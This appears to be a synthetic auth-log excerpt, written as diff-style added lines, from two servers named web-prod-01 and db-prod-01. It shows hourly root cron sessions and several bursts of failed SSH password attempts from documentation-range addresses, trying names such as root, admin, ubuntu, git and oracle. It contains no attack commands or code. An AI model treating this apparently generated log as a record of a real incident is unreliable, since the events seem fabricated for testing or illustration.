+2026-03-11T11:47:16.428183+00:00 web-prod-01 sshd[2615]: Invalid user admin from 198.51.100.180 port 57432
+2026-03-11T11:47:17.328183+00:00 web-prod-01 sshd[2615]: Failed password for invalid user admin from 198.51.100.180 port 57432 ssh2
+2026-03-11T12:17:01.449000+00:00 db-prod-01 CRON[24214]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T12:17:01.780000+00:00 web-prod-01 CRON[20884]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T12:17:02.449000+00:00 db-prod-01 CRON[24214]: pam_unix(cron:session): session closed for user root
+2026-03-11T12:17:02.780000+00:00 web-prod-01 CRON[20884]: pam_unix(cron:session): session closed for user root
+2026-03-11T13:17:01.004000+00:00 web-prod-01 CRON[25698]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T13:17:01.593000+00:00 db-prod-01 CRON[23785]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T13:17:02.004000+00:00 web-prod-01 CRON[25698]: pam_unix(cron:session): session closed for user root
+2026-03-11T13:17:02.593000+00:00 db-prod-01 CRON[23785]: pam_unix(cron:session): session closed for user root
+2026-03-11T14:17:01.129000+00:00 db-prod-01 CRON[25473]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T14:17:01.502000+00:00 web-prod-01 CRON[21567]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T14:17:02.129000+00:00 db-prod-01 CRON[25473]: pam_unix(cron:session): session closed for user root
+2026-03-11T14:17:02.502000+00:00 web-prod-01 CRON[21567]: pam_unix(cron:session): session closed for user root
+2026-03-11T15:17:01.473000+00:00 db-prod-01 CRON[23898]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T15:17:01.503000+00:00 web-prod-01 CRON[23023]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T15:17:02.473000+00:00 db-prod-01 CRON[23898]: pam_unix(cron:session): session closed for user root
+2026-03-11T15:17:02.503000+00:00 web-prod-01 CRON[23023]: pam_unix(cron:session): session closed for user root
+2026-03-11T15:31:55.286566+00:00 web-prod-01 sshd[4687]: Failed password for root from 198.51.100.99 port 30696 ssh2
+2026-03-11T15:31:59.286566+00:00 web-prod-01 sshd[2871]: Invalid user ubuntu from 198.51.100.99 port 32499
+2026-03-11T15:32:00.186566+00:00 web-prod-01 sshd[2871]: Failed password for invalid user ubuntu from 198.51.100.99 port 32499 ssh2
+2026-03-11T15:32:02.286566+00:00 web-prod-01 sshd[3784]: Invalid user git from 198.51.100.99 port 40540
+2026-03-11T15:32:03.186566+00:00 web-prod-01 sshd[3784]: Failed password for invalid user git from 198.51.100.99 port 40540 ssh2
+2026-03-11T15:32:08.286566+00:00 web-prod-01 sshd[4852]: Invalid user git from 198.51.100.99 port 36624
+2026-03-11T15:32:09.186566+00:00 web-prod-01 sshd[4852]: Failed password for invalid user git from 198.51.100.99 port 36624 ssh2
+2026-03-11T15:32:13.286566+00:00 web-prod-01 sshd[6432]: Invalid user ubuntu from 198.51.100.99 port 43433
+2026-03-11T15:32:14.186566+00:00 web-prod-01 sshd[6432]: Failed password for invalid user ubuntu from 198.51.100.99 port 43433 ssh2
+2026-03-11T16:17:01.519000+00:00 db-prod-01 CRON[23138]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T16:17:01.990000+00:00 web-prod-01 CRON[28103]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T16:17:02.519000+00:00 db-prod-01 CRON[23138]: pam_unix(cron:session): session closed for user root
+2026-03-11T16:17:02.990000+00:00 web-prod-01 CRON[28103]: pam_unix(cron:session): session closed for user root
+2026-03-11T17:17:01.273000+00:00 db-prod-01 CRON[24939]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T17:17:01.606000+00:00 web-prod-01 CRON[25688]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T17:17:02.273000+00:00 db-prod-01 CRON[24939]: pam_unix(cron:session): session closed for user root
+2026-03-11T17:17:02.606000+00:00 web-prod-01 CRON[25688]: pam_unix(cron:session): session closed for user root
+2026-03-11T18:17:01.772000+00:00 db-prod-01 CRON[22532]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T18:17:01.980000+00:00 web-prod-01 CRON[28440]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T18:17:02.772000+00:00 db-prod-01 CRON[22532]: pam_unix(cron:session): session closed for user root
+2026-03-11T18:17:02.980000+00:00 web-prod-01 CRON[28440]: pam_unix(cron:session): session closed for user root
+2026-03-11T19:17:01.266000+00:00 web-prod-01 CRON[29470]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T19:17:01.740000+00:00 db-prod-01 CRON[22555]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T19:17:02.266000+00:00 web-prod-01 CRON[29470]: pam_unix(cron:session): session closed for user root
+2026-03-11T19:17:02.740000+00:00 db-prod-01 CRON[22555]: pam_unix(cron:session): session closed for user root
+2026-03-11T20:17:01.966000+00:00 web-prod-01 CRON[22603]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T20:17:01.998000+00:00 db-prod-01 CRON[24056]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T20:17:02.966000+00:00 web-prod-01 CRON[22603]: pam_unix(cron:session): session closed for user root
+2026-03-11T20:17:02.998000+00:00 db-prod-01 CRON[24056]: pam_unix(cron:session): session closed for user root
+2026-03-11T20:53:05.721920+00:00 web-prod-01 sshd[6702]: Failed password for root from 198.51.100.45 port 57600 ssh2
+2026-03-11T20:53:08.721920+00:00 web-prod-01 sshd[7916]: Failed password for root from 198.51.100.45 port 44981 ssh2
+2026-03-11T20:53:13.721920+00:00 web-prod-01 sshd[3017]: Failed password for root from 198.51.100.45 port 59746 ssh2
+2026-03-11T20:53:18.721920+00:00 web-prod-01 sshd[4128]: Invalid user test from 198.51.100.45 port 36413
+2026-03-11T20:53:19.621920+00:00 web-prod-01 sshd[4128]: Failed password for invalid user test from 198.51.100.45 port 36413 ssh2
+2026-03-11T20:53:21.721920+00:00 web-prod-01 sshd[8409]: Invalid user oracle from 198.51.100.45 port 56223
+2026-03-11T20:53:22.621920+00:00 web-prod-01 sshd[8409]: Failed password for invalid user oracle from 198.51.100.45 port 56223 ssh2
+2026-03-11T20:53:26.721920+00:00 web-prod-01 sshd[8958]: Invalid user test from 198.51.100.45 port 57759
+2026-03-11T20:53:27.621920+00:00 web-prod-01 sshd[8958]: Failed password for invalid user test from 198.51.100.45 port 57759 ssh2
+2026-03-11T20:53:32.721920+00:00 web-prod-01 sshd[2161]: Invalid user ubuntu from 198.51.100.45 port 56826
+2026-03-11T20:53:33.621920+00:00 web-prod-01 sshd[2161]: Failed password for invalid user ubuntu from 198.51.100.45 port 56826 ssh2
+2026-03-11T21:17:01.290000+00:00 web-prod-01 CRON[23517]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T21:17:01.740000+00:00 db-prod-01 CRON[25350]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T21:17:02.290000+00:00 web-prod-01 CRON[23517]: pam_unix(cron:session): session closed for user root
+2026-03-11T21:17:02.740000+00:00 db-prod-01 CRON[25350]: pam_unix(cron:session): session closed for user root
+2026-03-11T22:17:01.617000+00:00 db-prod-01 CRON[28555]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T22:17:01.960000+00:00 web-prod-01 CRON[23793]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T22:17:02.617000+00:00 db-prod-01 CRON[28555]: pam_unix(cron:session): session closed for user root
+2026-03-11T22:17:02.960000+00:00 web-prod-01 CRON[23793]: pam_unix(cron:session): session closed for user root
+2026-03-11T23:17:01.356000+00:00 db-prod-01 CRON[22636]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T23:17:01.510000+00:00 web-prod-01 CRON[22716]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T23:17:02.356000+00:00 db-prod-01 CRON[22636]: pam_unix(cron:session): session closed for user root
+2026-03-11T23:17:02.510000+00:00 web-prod-01 CRON[22716]: pam_unix(cron:session): session closed for user root
